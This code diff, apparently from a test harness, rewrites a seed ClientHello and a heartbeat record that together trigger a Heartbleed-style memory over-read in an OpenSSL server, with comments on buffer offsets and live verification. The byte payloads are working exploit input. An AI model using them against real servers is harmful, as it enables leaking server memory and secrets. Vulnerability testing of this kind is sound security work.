@@ -631,10 +631,22 @@ P4_SECRET_MARKER = b"sovereign-p4-secret-marker"
 # parks the marker in the persistent record buffer (rbuf[17..43], below the
 # 14-byte overwrite of the next heartbeat, inside its 65535-byte read-overrun
 # window). Verified live against a production s_server (528-byte flight).
-P4_SECRET_RECORD = (bytes([0x16, 0x03, 0x01, 0x00, 0x2f,
-                           0x01, 0x00, 0x00, 0x2b, 0x03, 0x01])
-                    + P4_SECRET_MARKER + b"A" * 6
-                    + bytes([0x00, 0x00, 0x02, 0x00, 0x2f, 0x01, 0x00, 0x00, 0x00]))
+# The seed hello plants the marker inside a padding extension (RFC 7685,
+# ignored by the server) so it sits ~50 bytes deep in the persistent record
+# buffer — beyond the 52-byte clean hello and the 14-byte heartbeat of the
+# heartbeat connection (which overwrites rbuf[0..52] and [52..66]) and thus
+# inside the heartbeat's forward-copy overread window. The heartbeat itself
+# rides BEHIND a completed ClientHello on the same connection (a bare
+# heartbeat as the first record is 'unknown protocol' at the s23 layer).
+P4_SECRET_RECORD = (bytes([0x16, 0x03, 0x01, 0x00, 0x59])
+                    + bytes([0x01, 0x00, 0x00, 0x55, 0x03, 0x01])
+                    + b"P4" * 16
+                    + b"\x00"
+                    + b"\x00\x02\x00\x2f"
+                    + b"\x01\x00"
+                    + b"\x00\x2a"
+                    + b"\x00\x15\x00\x26"
+                    + b"Q" * 6 + P4_SECRET_MARKER + b"Q" * 6)
 P4_HB_TXN = (b"\x18\x03\x01" + b"\x00\x09"
              + b"\x01" + b"\xff\xff" + b"uid" + b"PPP")
 # Positive control (both legs answer this): a minimal ClientHello; the reply
